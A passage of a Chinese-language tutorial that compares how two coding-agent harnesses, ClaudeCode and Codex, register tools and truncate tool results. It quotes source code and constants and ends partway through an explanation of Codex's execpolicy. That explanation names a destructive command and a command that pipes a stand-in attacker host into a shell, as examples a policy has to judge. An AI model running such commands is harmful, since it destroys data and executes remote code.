+    <strong>速记：把 <code>Option</code> 想成「一个最多装 1 个元素的容器」</strong>，那两种 <code>.map()</code> 其实是同一个意思——<em>对容器里的每个元素做变换</em>，只不过一个容器里可能有 100 个元素，另一个最多 1 个。这么一想就再也不会搞混了。<br><br>
+    <strong>然后逐节读这条链</strong>（<code>input_schema</code> 的类型是 <code>Option&lt;JsonSchema&gt;</code>，也就是「可能有、可能没有的一份参数 schema」）：
+    <ul>
+      <li><strong><code>.as_ref()</code></strong>：把 <code>Option&lt;T&gt;</code> 变成 <code>Option&lt;&amp;T&gt;</code>——<em>「我只想借来看一眼，不要把里面的东西搬走」</em>。<br>
+      <strong>这里要动用 Rust 那条最核心的规矩了，前面（<code>"step".to_string()</code> 那条）欠着没讲，现在补上：Rust 里每份数据只有<em>一个</em>主人。你把它传给别人，默认就是把「所有权」整个交出去（术语叫 <strong>move / 搬走</strong>），原来那个变量从此作废、不能再用；想让别人只是看一眼，就得<em>显式</em>地把「引用」借出去。</strong>（C++ 里最接近的直觉：传值 ＝ 把东西交出去，传 <code>const&amp;</code> ＝ 借给他看。区别在于 Rust 把这条规矩交给编译器强制执行了。完整版见 <a href="../foundations/f3-reading-ts-rust-for-cpp.html">前置3 · 读 TS / Rust 要认的语法</a>。）<br>
+      代回这段代码就通了：<strong>不写 <code>as_ref()</code>，schema 就被从 <code>definition</code> 里<em>搬走</em>了</strong>；可下面算 <code>output_type</code> 时还要接着用 <code>definition</code>，编译器当场不干。<em>读代码时它可以当噪音略过，记住「借用，不是拿走」就行。</em></li>
+      <li><strong><code>.map(render_json_schema_to_typescript)</code></strong>：<em>有 schema 的话</em>，就把它渲染成一段 TypeScript 类型文本。注意括号里直接写了个<strong>函数名</strong>、没有加 <code>(...)</code>——这是把<em>函数本身</em>当参数传进去（≈ C++ 传一个函数指针 / 传一个可调用对象），而不是「调用它」。这一步之后，手里的东西是 <code>Option&lt;String&gt;</code>：<em>要么是一段渲染好的类型文本，要么还是空。</em></li>
+      <li><strong><code>.unwrap_or_else(|| "unknown".to_string())</code></strong>：<strong>「拆封，空了就用这个兜底」。</strong><code>|| ...</code> 是一个<strong>不带参数的闭包</strong>——<em>还是那个东西：一小段能当值传的代码</em>；竖线里本该夹参数，这里没有参数，所以是空的。整句读作：<em>Option 里有值 → 就用那个值；是空的 → 就现场执行这段代码，拿它算出来的 <code>"unknown"</code> 当默认值。</em><strong>注意：传进去的不是「<code>"unknown"</code> 这个值」，而是「一段将来可能被执行、执行了才产出这个值的代码」</strong>——这个区别就是下面那两条的全部要点。</li>
+    </ul>
+    <strong>那它跟前面见过的 <code>unwrap_or(默认值)</code> 差在哪？</strong>就差一个「<em>什么时候把默认值算出来</em>」：
+    <ul>
+      <li><code>unwrap_or(x)</code>：<strong><code>x</code> 无论如何都会先被算出来</strong>（哪怕盒子里有值、根本用不上它）。</li>
+      <li><code>unwrap_or_else(|| 算一个)</code>：<strong>只有真的空了，才去执行那个闭包。</strong><em>懒求值。</em></li>
+    </ul>
+    这里为什么非要 <code>_else</code>？因为默认值 <code>"unknown".to_string()</code> <strong>要现场分配一个堆上的字符串</strong>——不 <em>lazy</em> 一下，那就是每个工具都白白 <code>malloc</code> 一次然后立刻扔掉。<strong>动机很朴素：能不构造，就别构造。</strong><br><br>
+    <strong>整条链一句话：「有 schema 就渲染成 TS 类型；没有就写 <code>unknown</code>。」</strong>——就这么点事，Rust 把 <code>if (opt) { ... } else { ... }</code> 写成了一条链。
+  </div>
+
+  <p>产出的是形如 <code>mcp__foo__bar(args: { x: string }): Promise&lt;CallToolResult&lt;{ y: number }&gt;&gt;;</code> 的 TypeScript 声明，塞进 <code>exec</code> 的 description 里。<strong>顺便你就明白了 <code>unknown</code> 那个兜底在实践中意味着什么</strong>：某个工具没给参数 schema，模型在 JS 里看到的签名就是 <code>args: unknown</code>——<em>「这函数收什么参数？不知道，你自己看着办。」</em>不炸，但模型基本只能靠 description 里的自然语言猜。<strong>又一次印证：schema 是模型唯一的说明书，缺了它就只能靠猜。</strong></p>
+
+  <div class="key">
+    <span class="l">第七站结论 · 同一份规格，两种讲法</span>
+    <strong>JSON Schema 是给 Direct 模式的，TypeScript 是给 Code Mode 的，源头是同一份 <code>JsonSchema</code> struct。</strong>换句话说：同一份工具规格，被渲染成两种「语言」讲给模型听——一种是机器可校验的 JSON，一种是程序员看惯的类型签名。<code>output_schema</code> 在第一种语言里被 <code>#[serde(skip)]</code> 丢掉，在第二种语言里却是主角。
+  </div>
+
+  <p>补两个细节：<code>is_hidden_by_code_mode_only()</code>（<code>spec_plan.rs:430-441</code>）在 CodeModeOnly 模式下把所有嵌套工具从模型可见清单里摘掉——<strong>模型只看到 <code>exec</code> 和 <code>wait</code> 两个工具</strong>，工具清单的负债从「几十份 schema」压缩成「两份 + 一段 TS 声明」。另外，只有在 CodeModeOnly 且存在 MCP 工具时，才会额外注入一整段 <code>MCP_TYPESCRIPT_PREAMBLE</code>（MCP <code>CallToolResult</code> 的完整 TS 类型定义，<code>description.rs:45-120</code>）——<em>能不发的，就不发。</em></p>
+
+  <h2>负债的另一头：工具<em>结果</em>也要塞回上下文</h2>
+
+  <p>前面整页都在讲「工具说明进上下文要花钱」。但别忘了另一头：<strong>工具跑完的结果同样要塞回上下文。</strong>一个 <code>grep</code> 匹配到几万行、一个 <code>cat</code> 读了个 10MB 的日志——结果直接灌回去，一秒钟就能吃光你的 context window。两边都修了多层防线。</p>
+
+  <div class="vs">
+    <div class="cc">
+      <h4><span class="tag tag-cc">ClaudeCode</span> 超长就落盘，给模型一段预览</h4>
+      <p>每个工具必须声明 <code>maxResultSizeChars</code>；系统级硬顶 <code>DEFAULT_MAX_RESULT_SIZE_CHARS = 50_000</code> 字符。超了就把完整结果<strong>写进磁盘文件</strong>，只给模型看 2000 字节的预览 + 文件路径。</p>
+      <span class="src">src/constants/toolLimits.ts · toolResultStorage.ts</span>
+    </div>
+    <div class="cx">
+      <h4><span class="tag tag-cx">Codex</span> 中间截断，保头保尾</h4>
+      <p>默认策略 <code>Tokens(10000)</code>。裁剪用<strong>中间截断</strong>——保留开头和结尾、砍掉中间，因为编译错误、测试输出这类文本往往「开头是命令、结尾是结论」。</p>
+      <span class="src">utils/output-truncation/src/lib.rs</span>
+    </div>
+  </div>
+
+  <h3>ClaudeCode 的三级防线</h3>
+
+  <p><strong>第 1 级：工具自己截。</strong>Bash 用一个 <code>EndTruncatingAccumulator</code> 在流式收集输出时就边收边截；Read 用 <code>maxTokens</code>/<code>maxSizeBytes</code> 自限。</p>
+
+  <p><strong>第 2 级：单条结果超阈值就落盘。</strong>先看常量表：</p>
+
+  <pre><code>// src/constants/toolLimits.ts
+export const DEFAULT_MAX_RESULT_SIZE_CHARS = 50_000        // 系统级硬顶
+export const MAX_TOOL_RESULT_TOKENS = 100_000
+export const BYTES_PER_TOKEN = 4
+export const MAX_TOOL_RESULT_BYTES = 400_000
+export const MAX_TOOL_RESULTS_PER_MESSAGE_CHARS = 200_000  // 单条 user message 的总预算
+export const TOOL_SUMMARY_MAX_LENGTH = 50</code></pre>
+
+  <p>而每个工具自己声明的阈值差别很大：</p>
+
+  <div class="tw">
+    <table>
+      <thead><tr><th>工具</th><th><code>maxResultSizeChars</code></th><th>出处</th></tr></thead>
+      <tbody>
+        <tr><td><strong>Read</strong></td><td><strong><code>Infinity</code></strong>（硬性豁免，永不落盘）</td><td><code>FileReadTool.ts:342</code></td></tr>
+        <tr><td>Grep</td><td><code>20_000</code></td><td><code>GrepTool.ts:164</code></td></tr>
+        <tr><td>Bash / PowerShell</td><td><code>30_000</code></td><td><code>BashTool.tsx:424</code></td></tr>
+        <tr><td>McpAuth</td><td><code>10_000</code></td><td><code>McpAuthTool.ts:71</code></td></tr>
+        <tr><td>其余（约 30 个）</td><td><code>100_000</code></td><td>—</td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <p>但声明归声明，<strong>真正生效的阈值</strong>还要再过一道函数，而这道函数里藏着一个很硬的态度：</p>
+
+  <pre><code>// src/utils/toolResultStorage.ts:55-78
+export function getPersistenceThreshold(toolName: string, declaredMaxResultSizeChars: number): number {
+  // Infinity = hard opt-out. Read self-bounds via maxTokens; persisting its
+  // output to a file the model reads back with Read is circular. Checked
+  // before the GB override so tengu_satin_quoll can't force it back on.
+  if (!Number.isFinite(declaredMaxResultSizeChars)) return declaredMaxResultSizeChars
+  const overrides = getFeatureValue_CACHED_MAY_BE_STALE&lt;Record&lt;string, number&gt; | null&gt;('tengu_satin_quoll', {})
+  const override = overrides?.[toolName]
+  if (typeof override === 'number' &amp;&amp; Number.isFinite(override) &amp;&amp; override &gt; 0) return override
+  return Math.min(declaredMaxResultSizeChars, DEFAULT_MAX_RESULT_SIZE_CHARS)
+}</code></pre>
+
+  <p><strong>先把这段注释里的黑话翻译一下</strong>：<code>GB</code> ＝ <strong>GrowthBook</strong>，就是前面讲过的那套<em>远程功能开关系统</em>（<em>不是 Gigabyte</em>）；<code>tengu_satin_quoll</code> 是其中一个开关的名字，它的值是一张 <code>Record&lt;string, number&gt;</code>——<strong>「工具名 → 阈值」的映射表</strong>（<code>Record&lt;K,V&gt;</code> ≈ <code>unordered_map&lt;K,V&gt;</code>，前面刚讲过），运维可以远程改它，给某个工具单独调阈值。函数名里那句 <code>_CACHED_MAY_BE_STALE</code> 也很实诚：<em>「这是缓存值，可能是旧的」</em>。<br>
+  于是注释那句 <em>"Checked before the GB override so tengu_satin_quoll can't force it back on"</em> 就通了：<strong>「这个判断故意放在远程开关覆盖<em>之前</em>，免得有人远程把它强行打开。」</strong></p>
+
+  <p>三个读点：</p>
+  <ul>
+    <li><strong>声明 <code>100_000</code> 的工具，实际阈值是 <code>min(100k, 50k) = 50k</code></strong>——系统硬顶说了算。</li>
+    <li><strong>Read 的 <code>Infinity</code> 是硬性豁免</strong>，理由绝妙：<em>「把 Read 的输出落盘、再让模型用 Read 把它读回来，是循环。」</em></li>
+    <li><strong>而这个豁免的判断，故意放在远程开关（GrowthBook）覆盖<em>之前</em>。</strong>——<strong>一个逻辑上不成立的行为，不允许被远程配置意外启用。</strong>这是很成熟的防御姿势：<em>有些东西，连你自己的运维后台都不该有权限打开。</em></li>
+  </ul>
+
+  <p>超阈值之后：完整结果写到 <code>&lt;projectDir&gt;/&lt;sessionId&gt;/tool-results/&lt;toolUseId&gt;.txt</code>，用 <code>flag: 'wx'</code>（文件已存在就跳过，避免重放时重写）。模型看到的是这样一段：</p>
+
+  <pre><code>// src/utils/toolResultStorage.ts:189-199
+export function buildLargeToolResultMessage(result: PersistedToolResult): string {
+  let message = `${PERSISTED_OUTPUT_TAG}\n`      // '&lt;persisted-output&gt;'
+  message += `Output too large (${formatFileSize(result.originalSize)}). Full output saved to: ${result.filepath}\n\n`
+  message += `Preview (first ${formatFileSize(PREVIEW_SIZE_BYTES)}):\n`   // PREVIEW_SIZE_BYTES = 2000
+  message += result.preview
+  message += result.hasMore ? '\n...\n' : '\n'
+  message += PERSISTED_OUTPUT_CLOSING_TAG
+  return message
+}</code></pre>
+
+  <p><strong>注意这个设计的优雅之处：模型没有丢失信息，它只是<em>拿到了一个指针</em>。</strong>想看全文？用 Read 工具去读那个文件，还能带 offset/limit 分段读。<em>把「大结果」从值传递变成了引用传递。</em>（连预览的切分都讲究：<code>generatePreview()</code>（<code>:339-356</code>）在 2000 字节内找<strong>最后一个换行</strong>切——但只在这个换行位于 50% 之后时才用它，免得切出半行乱码。）</p>
+
+  <p><strong>第 3 级：单条 user message 的聚合预算。</strong>为什么还要这一层？注释讲得很清楚（<code>toolLimits.ts:36-48</code>）：<strong>单个工具的 50k 上限，挡不住「10 个并行工具 × 每个 40k = 400k」一起挤进同一条 user message。</strong>（还记得吗——工具结果是塞在一条 <code>role: "user"</code> 的消息里的。）于是有了 <code>MAX_TOOL_RESULTS_PER_MESSAGE_CHARS = 200_000</code> 这一层总预算（<code>enforceToolResultBudget()</code>，<code>:769</code>）。</p>
+
+  <p>而这一层的实现，又一次绕回了 prompt cache：</p>
+
+  <pre><code>// src/utils/toolResultStorage.ts:390-393
+export type ContentReplacementState = {
+  seenIds: Set&lt;string&gt;                  // 见过的 tool_use_id：命运锁死
+  replacements: Map&lt;string, string&gt;     // 已被替换的：存下那个精确的 preview 字符串
+}</code></pre>
+
+  <p>候选结果被分成三堆（<code>partitionByPriorDecision()</code>，<code>:649</code>）：</p>
+  <ul>
+    <li><strong>已经替换过的</strong> → 每轮<em>直接从 Map 里取那个字符串重放</em>。零 I/O、字节完全一致、不可能失败。</li>
+    <li><strong>已经见过但当时没替换的</strong> → <strong>永远不会被替换</strong>。哪怕现在超预算了也不动它——因为改了就破 cache。</li>
+    <li><strong>新来的（fresh）</strong> → 只在这一堆里按体积从大到小挑，挑到总量降到限额以下为止（<code>selectFreshToReplace()</code>，<code>:675</code>）。</li>
+  </ul>
+
+  <p>替换记录还要写进 transcript，好让会话 resume 时能重建。注释解释了为什么存字符串而不是「重新生成一遍」：</p>
+
+  <blockquote><p><em>「<code>replacement</code> is the exact string the model saw — stored rather than derived on resume so code changes to the preview template, size formatting, or path layout can't silently break prompt cache.」</em><br>
+  （存的是模型<strong>当时真正看到的那个字符串</strong>。不在 resume 时重新推导，是因为——你哪天改了预览模板、改了文件大小的格式化方式、改了路径布局，重新推导出来的字节就跟当初不一样了，prompt cache 会<strong>无声无息地</strong>坏掉。）</p></blockquote>
+
+  <p><strong>「决策一旦做出，就永久冻结」——这是整页出现频率最高的一条纪律。</strong></p>
+
+  <p><strong>第 4 级（时间维度）：microcompact。</strong>老的工具结果内容会被整个清空成 <code>'[Old tool result content cleared]'</code>（<code>toolResultStorage.ts:34</code>）——这属于「上下文压缩」的地盘了，见 <a href="05-context-state.html">05 · Context &amp; State</a>。</p>
+
+  <h3>Codex：中间截断 + 20% 的转义余量</h3>
+
+  <pre><code>// codex-rs/utils/output-truncation/src/lib.rs:12
+pub fn formatted_truncate_text(content: &amp;str, policy: TruncationPolicy) -&gt; String {
+    if content.len() &lt;= policy.byte_budget() {
+        return content.to_string();
+    }
+    let original_token_count = approx_token_count(content);
+    let total_lines = content.lines().count();
+    let result = truncate_text(content, policy);
+    format!(
+        "Warning: truncated output (original token count: {original_token_count})\nTotal output lines: {total_lines}\n\n{result}"
+    )
+}
+
+pub fn truncate_text(content: &amp;str, policy: TruncationPolicy) -&gt; String {
+    match policy {
+        TruncationPolicy::Bytes(bytes) =&gt; truncate_middle_chars(content, bytes),
+        TruncationPolicy::Tokens(tokens) =&gt; truncate_middle_with_token_budget(content, tokens).0,
+    }
+}</code></pre>
+
+  <p>两个亮点：<strong>① 中间截断（保头保尾）</strong>——对「开头是命令、结尾是结论」的输出最友好；<strong>② 明确告诉模型它丢了多少</strong>（原始 token 数、总行数）。模型知道「这里被砍过」，就有机会决定要不要换个方式再看一遍。</p>
+
+  <p>还有几个耐人寻味的常量和细节：</p>
+  <ul>
+    <li>默认策略：Rust 侧 fallback 是 <code>Bytes(10_000)</code>（<code>openai_models.rs:701</code>），但 <code>models.json</code> 里<strong>每个模型都覆盖成 <code>{"mode": "tokens", "limit": 10000}</code></strong>——所以实际生效的是 <strong>10000 tokens</strong>。</li>
+    <li>裁剪时用的预算是 <strong><code>policy * 1.2</code></strong>（<code>context_manager/history.rs:371</code>）——给 JSON 转义和包装开销留 20% 余量。<em>因为这段文本还要被再序列化一次塞进请求体，引号和反斜杠会膨胀。</em>这个 1.2 在 MCP 输出那边也一模一样（<code>context.rs:146</code>）。</li>
+    <li>多个内容项时（<code>lib.rs:83-145</code>）：按预算逐个消费文本项；<strong>图片和加密项不占预算、全部保留</strong>；预算耗尽后的文本项统计成一句 <code>"[omitted {n} text items ...]"</code>。</li>
+    <li>模型可以在参数里请求 <code>max_output_tokens</code>，<strong>但会被策略上限 clamp 住</strong>（<code>context.rs:409-411</code>），description 里也明说了：<em>"larger requests may be capped by policy."</em>——<strong>让模型提要求，但别让它说了算。</strong></li>
+    <li>日志预览的预算跟模型的<strong>故意脱钩</strong>：<code>TELEMETRY_PREVIEW_MAX_BYTES = 2 * 1024</code>、<code>TELEMETRY_PREVIEW_MAX_LINES = 64</code>（<code>tool_output.rs:11-13</code>）。</li>
+  </ul>
+
+  <div class="key">
+    <span class="l">第八站结论 · 结果也是负债</span>
+    <strong>工具的<em>说明书</em>要花钱，工具的<em>结果</em>同样要花钱——而且结果的体积你根本控制不了</strong>（一个 grep 可以吐出几万行）。两边的答案殊途同归：<br>
+    <strong>① 一律设上限，而且是好几层</strong>（工具自己截 → 单条结果的阈值 → 整条消息的总预算 → 时间维度上清空旧结果）。<br>
+    <strong>② 别把大结果直接灌回去，把它变成一个「指针」</strong>：CC 落盘 + 给预览和路径，模型想看全文就自己用 Read 去读。<em>从值传递变成引用传递。</em><br>
+    <strong>③ 砍掉了多少，要明说给模型听</strong>（Codex 直接把原始 token 数和总行数写在截断输出的开头）——<em>模型知道自己被砍过，才有机会换个方式再看一遍。</em><br>
+    <strong>④ 而所有裁剪决策，一旦做出就永久冻结、原样重放</strong>——又绕回了第五站那条命根子：<em>字节不许抖。</em>
+  </div>
+
+  <div class="key">
+    <span class="l">纯血的 harness 经验，值得抄进笔记本</span>
+    <strong>空的工具结果，会让某些模型直接吐出停止序列、当场结束这一轮、零输出。</strong>
+    <pre><code>// src/utils/toolResultStorage.ts:280-295
+// inc-4586: Empty tool_result content at the prompt tail causes some models
+// (notably capybara) to emit the \n\nHuman: stop sequence and end their turn
+// with zero output. ... Inject a short marker so the model always has something to react to.
+if (isToolResultContentEmpty(content)) {
+  logEvent('tengu_tool_empty_result', { toolName: ... })
+  return { ...toolResultBlock, content: `(${toolName} completed with no output)` }
+}</code></pre>
+    对策：结果为空时注入一句 <code>(ToolName completed with no output)</code>，让模型总有点东西可以「接话」。<strong>这种坑，你不踩一次是想不到的</strong>——而它带着事故编号（inc-4586）永久留在了代码里。
+  </div>
+
+  <h2>注册表最终怎么被消费：执行链</h2>
+
+  <p>最后收个尾：模型吐出一个 <code>tool_use</code> 之后，注册表是怎么被用起来的。两边的顺序高度一致，而且<strong>每一步都是一道闸门</strong>。</p>
+
+  <p>CC 的 <code>checkPermissionsAndCallTool()</code>（<code>services/tools/toolExecution.ts:599</code>）：</p>
+  <ol>
+    <li><strong><code>inputSchema.safeParse(input)</code></strong>——zod 校验。失败就返回 <code>&lt;tool_use_error&gt;InputValidationError: ...&lt;/tool_use_error&gt;</code>。而且错误信息是<em>翻译过的人话</em>：<code>formatZodValidationError()</code>（<code>utils/toolErrors.ts:66</code>）把「缺字段 / 多了不认识的字段 / 类型不对」三类拆开分别说清楚，必要时再追加前面那段「schema 没发给你」的提示。</li>
+    <li><strong><code>tool.validateInput?.()</code></strong>——工具自己的业务校验。</li>
+    <li>防御性地剥掉一些内部字段。</li>
+    <li><strong>PreToolUse hooks + <code>canUseTool</code> 权限检查</strong>——<em>就是<a href="#hooks">前面定义过</a>的那种「你自己配在 <code>settings.json</code> 里、工具执行前自动跑一遍」的脚本，它能拦下这次调用、甚至改写参数。</em>（这一层的完整规则引擎是下一页 <a href="04-policy-sandbox.html">04 · Policy &amp; Sandbox</a> 的主场。）</li>
+    <li><strong><code>tool.call()</code></strong>——真正执行。</li>
+    <li>PostToolUse hooks → 结果进 <code>processToolResultBlock()</code>（就是上面那套裁剪/落盘）。</li>
+  </ol>
+
+  <p><strong>并发是按工具的 <code>isConcurrencySafe(input)</code> 分批的</strong>（<code>toolOrchestration.ts:19</code> 的 <code>runTools()</code>）：把模型这一轮吐出的一串 tool_use 切成「连续的同类分区」，safe 的一批并发跑（上限 10，可用 <code>CLAUDE_CODE_MAX_TOOL_USE_CONCURRENCY</code> 改），unsafe 的串行跑。<strong>注意「连续分区」这个词</strong>——它不是把所有只读工具挑出来一起跑，而是保持模型给出的顺序、只在连续的同类之间并发，这样先后依赖不会被打乱。（另外 <code>contextModifier</code> 这种能改会话状态的返回值，<em>只对非并发安全的工具生效</em>——并发批次里的修改要排队到批次结束后统一 apply，<code>Tool.ts:329</code>。）</p>
+
+  <p>Codex 的 <code>ToolRegistry::dispatch_any_with_terminal_outcome()</code>（<code>registry.rs:405-670</code>）大同小异，但有两个地方值得单挑出来：</p>
+
+  <ul>
+    <li><strong>查不到这个工具怎么办？</strong>→ 返回 <code>unsupported_tool_call_message</code>（<code>:734-739</code>），<strong>告诉模型，不 panic。</strong>这背后是 <code>FunctionCallError</code> 的二分设计：<code>RespondToModel</code>（把错误喂回模型，让它自己纠正）vs <code>Fatal</code>（中止整个 turn）。<em>「工具不存在」属于前者——模型只是记错了名字，不是天塌了。</em></li>
+    <li><strong>hook 的权力比你想的大</strong>（<em>再提醒一次：hook ＝ 用户配在配置文件里、由 harness 到点自动拉起来的外部脚本</em>）：PreToolUse hook 可以 <code>Blocked(message)</code> 直接拦下，<em>也可以返回 <code>updated_input</code> 改写工具参数</em>（<code>:495-539</code>）；PostToolUse hook 可以拒绝结果，也可以给一段 <code>feedback_message</code>——这时 <code>PostToolUseFeedbackOutput</code>（<code>:186-207</code>）会<strong>把模型可见的输出换掉，但原始输出仍然保留给日志和 code-mode</strong>。<em>又是「一个输出四张脸」的直接后果。</em></li>
+  </ul>
+
+  <p><strong>并行判定</strong>在 Codex 这边保守得多：<code>supports_parallel_tool_calls()</code> 默认 <code>false</code>，只有极少数返回 <code>true</code>——<code>tool_search</code>（<code>handlers/tool_search.rs:106</code>）、以及声明了 <code>read_only_hint</code> 的 MCP 工具（<code>handlers/mcp.rs:76-87</code>，注释：「实现正确的 MCP server 应该能容忍对只读工具的并行调用」——<em>「应该」两个字里全是无奈</em>）。</p>
+
+  <h2>对照表（含确切常量）</h2>
+
+  <div class="tw">
+    <table>
+      <thead>
+        <tr><th>维度</th><th>ClaudeCode</th><th>Codex</th></tr>
+      </thead>
+      <tbody>
+        <tr><td>「注册表」形态</td><td><code>tools.ts</code> 手写数组 <code>getAllBaseTools()</code></td><td><code>spec_plan.rs</code> 命令式 if-chain + 每 turn 重建 <code>HashMap</code></td></tr>
+        <tr><td>自动注册 / 派生宏</td><td>无</td><td>无（刻意不用 <code>schemars</code> / <code>#[tool]</code> / <code>inventory</code>）</td></tr>
+        <tr><td>工具契约</td><td><code>Tool</code> 接口 50+ 字段（约一半是 UI 渲染）</td><td><code>ToolExecutor</code> trait：<code>spec()</code> + <code>handle()</code> 同体</td></tr>
+        <tr><td>参数 schema 来源</td><td>Zod v4 <code>strictObject</code> → JSON Schema（<code>WeakMap</code> 按对象身份缓存）</td><td>手写 <code>JsonSchema</code> struct + <code>BTreeMap</code> 保序</td></tr>
+        <tr><td>发给模型的形态</td><td>一种：name + description + input_schema</td><td>五种：<code>Function</code> / <code>Namespace</code> / <code>ToolSearch</code> / <code>WebSearch</code> / <code>Freeform</code>(lark 文法)</td></tr>
+        <tr><td>可见性档位</td><td><code>shouldDefer</code> / <code>alwaysLoad</code> 两态</td><td><code>ToolExposure</code> 四档：Direct / Deferred / DirectModelOnly / Hidden</td></tr>
+        <tr><td>工具粒度</td><td>细（CRUD 拆 5 个工具）+ 元工具兜底（Skill / Agent / ToolSearch / REPL）</td><td>粗（无 read_file/write_file，全走 shell；编辑只有 <code>apply_patch</code>）</td></tr>
+        <tr><td>渐进式披露触发</td><td>deferred 体积 &gt; context 的 <strong>10%</strong>（<code>DEFAULT_AUTO_TOOL_SEARCH_PERCENTAGE = 10</code>）</td><td>只要有 ≥1 个 <code>Deferred</code> 工具就挂 <code>tool_search</code></td></tr>
+        <tr><td>tool_search 算法</td><td>关键词打分（精确 +10/+12，<code>searchHint</code> +4，desc +2）</td><td>BM25（<code>bm25</code> crate，英文分词，纯本地）</td></tr>
+        <tr><td>默认返回条数</td><td><code>max_results</code> 默认 <strong>5</strong></td><td><code>TOOL_SEARCH_DEFAULT_LIMIT = 8</code></td></tr>
+        <tr><td>MCP 默认曝光</td><td><code>isMcp</code> → 默认 defer（<code>_meta['anthropic/alwaysLoad']</code> 可反悔）</td><td>开了 tool_search → <code>direct_tools</code> 直接清空，MCP 全部 Deferred</td></tr>
+        <tr><td>MCP annotations 的下游</td><td><code>readOnlyHint</code> → 只读 + 可并发（<strong>真进调度</strong>）；<code>destructiveHint</code>/<code>openWorldHint</code> → <strong>只用于 UI 标签和 <code>--print</code> 输出</strong></td><td>三个 hint 一起进 <code>requires_mcp_tool_approval()</code>（<strong>真决定要不要问用户</strong>），<strong>没申报一律按最坏情况</strong>；并打包给 guardian 审查员</td></tr>
+        <tr><td>野 schema 处理</td><td>不压缩（只截断 MCP description）</td><td>sanitize → prune → <strong>四道有损压缩 pass</strong>，预算 <code>MAX_COMPACT_TOOL_SCHEMA_BYTES = 5_000</code> 字节，深度上限 <code>3</code></td></tr>
+        <tr><td>描述预算</td><td>MCP desc ≤ <strong>2048</strong>；Skill 列表 1% context，每条 <strong>250</strong> 字符</td><td>无硬预算，靠上面那条压缩管线兜底</td></tr>
+        <tr><td>MCP 名字策略</td><td>规范化成 <code>mcp__server__tool</code>；权限永远按全限定名匹配</td><td><code>MAX_TOOL_NAME_LENGTH = 64</code>，撞名/超长时截断 + <strong>12 位 SHA1</strong> 后缀；分隔符 <code>__</code></td></tr>
+        <tr><td>strict function calling</td><td>仅 <strong>7 个</strong>工具（Bash/Read/Edit/Write/Grep/TodoWrite/PowerShell），还需 gate + 模型支持</td><td>恒 <code>false</code>（TODO 从未兑现，完全不用 Structured Outputs）</td></tr>
+        <tr><td>outputSchema 发给模型</td><td><strong>否</strong>（3 处非模型消费点：<code>mcp serve</code> + 2 个 UI）</td><td><strong>否</strong>（<code>#[serde(skip)]</code>；唯一用途是给 code-mode 渲染 TS 签名）</td></tr>
+        <tr><td>结果裁剪</td><td>单条 <strong>50k</strong> 字符硬顶 / 单消息 <strong>200k</strong> / 超阈值落盘给预览（<strong>Read 豁免为 <code>Infinity</code></strong>）</td><td>默认 <code>Tokens(10000)</code>，<strong>中间截断</strong>（保头尾）+ <code>policy × 1.2</code> 转义缓冲</td></tr>
+        <tr><td>字符 / token 估算</td><td><code>CHARS_PER_TOKEN = 2.5</code>（tool search，估 JSON schema）/ <code>= 4</code>（skill 预算，估英文散文）——<em>两个文件里的两个同名常量，故意取不同值</em></td><td>5000 字节 ≈ 1k token（约 5 字节/token 的粗代理）</td></tr>
+        <tr><td>并发工具</td><td>只读工具才并发，连续分区，上限 <strong>10</strong>（<code>CLAUDE_CODE_MAX_TOOL_USE_CONCURRENCY</code>）</td><td>默认串行；仅 <code>tool_search</code> / 只读 MCP 等少数 opt-in</td></tr>
+        <tr><td>第二套调用协议</td><td><code>REPL</code> 工具（把多个工具吞进一个 VM，仅内部可见）</td><td><strong>Code Mode</strong>：模型写 JS 编排工具；<code>gpt-5.6-*</code> 三个模型默认 <code>code_mode_only</code></td></tr>
+      </tbody>
+    </table>
+  </div>
+
+  <h2>两边都「没做」或做得很轻的地方</h2>
+
+  <p>这些空白本身就是设计信号，而且高度一致：</p>
+
+  <ul>
+    <li><strong>都没有真正的注册表对象 / 插件机制。</strong>工具是硬编码数组（CC）或命令式 if-chain（CX）。<strong>第三方扩展的唯一途径都是 MCP</strong>，没有本地插件加载。</li>
+    <li><strong>都没有工具版本化。</strong>CC 靠 <code>aliases</code> 多认旧名，CX 靠 <code>ToolExposure::Hidden</code> 让 legacy 工具苟活——没有 semver、没有废弃期、没有 schema 迁移。</li>
+    <li><strong>都不把 outputSchema 发给模型。</strong>模型对返回值形状一无所知，只能靠 description 里的自然语言。</li>
+    <li><strong>都不靠 schema 的 strict 保证输入正确。</strong>主防线是执行前的校验器（CC 的 <code>safeParse()</code> / CX 的 <code>parse_arguments::&lt;T&gt;()</code>），失败了把错误喂回模型让它重试。</li>
+    <li><strong>权限都不靠「工具身份」，而靠执行时判断。</strong>CC 的工具级 <code>checkPermissions</code> 默认 <code>allow</code>（把决定权交给上层规则引擎）；CX 更极端——除了 MCP 那三个 hint（还只用于「要不要问用户」和并行判定），它根本<em>不</em>在工具定义里声明「我会写文件 / 我会联网」这类属性。安全靠的是另外两样东西，在<strong>真正要执行的那一刻</strong>、盯着<strong>命令的实际内容</strong>来判断：<strong>沙箱</strong> ＋ <strong>execpolicy</strong>。<em>（execpolicy 是什么？下面这个 note 一次讲清。）</em></li>
+    <li><strong>都没有工具调用的重试 / 幂等语义。</strong>失败了就是把错误告诉模型，由模型决定要不要再来一次。</li>
+    <li><strong>CC 的 <code>Tool</code> 接口把 UI 渲染和模型契约焊死在一起</strong>（50 多个字段里一半是终端渲染），想在非终端环境复用工具，得把 <code>renderXxx</code> 全部塞空实现。<strong>CX 则每 turn 重建一次注册表</strong>，配置立刻生效，代价是重复构造几十个对象。各有各的债。</li>
+  </ul>
+
+  <div class="note" id="execpolicy-note">
+    <strong>把 <code>execpolicy</code> 讲清楚——它是上面那条「安全不看工具身份、只看命令内容」的关键，不解释这句话等于没说。</strong><br><br>
+    <strong>先想清楚 Codex 面临的处境。</strong>它<em>没有</em> Read / Write / Grep 这些细粒度工具（还记得吗——「Codex 一律粗：给模型一台电脑」），模型想干任何事，最后基本都归结成<strong>一件事</strong>：<em>跑一条 shell 命令</em>。于是「这个操作安不安全」这个问题，在 Codex 这边就退化成了一个非常具体的问题——<br>
+    <strong>「<code>rm -rf /</code>、<code>curl evil.com | sh</code>、<code>ls -la</code>……眼前这条<em>命令行字符串</em>，能不能放它过去？」</strong><br><br>
+    <strong><code>execpolicy</code> 就是回答这个问题的那个模块</strong>（Codex 里的一个独立 crate，<code>codex-rs/execpolicy/</code>）。它干的活可以粗暴地概括成：<em>把即将执行的命令拆成「程序名 + 一串参数」，拿去跟一套预先写好的规则比对，然后吐一个判决：<strong>直接放行 / 得先问用户 / 一律禁止</strong>。</em><br><br>
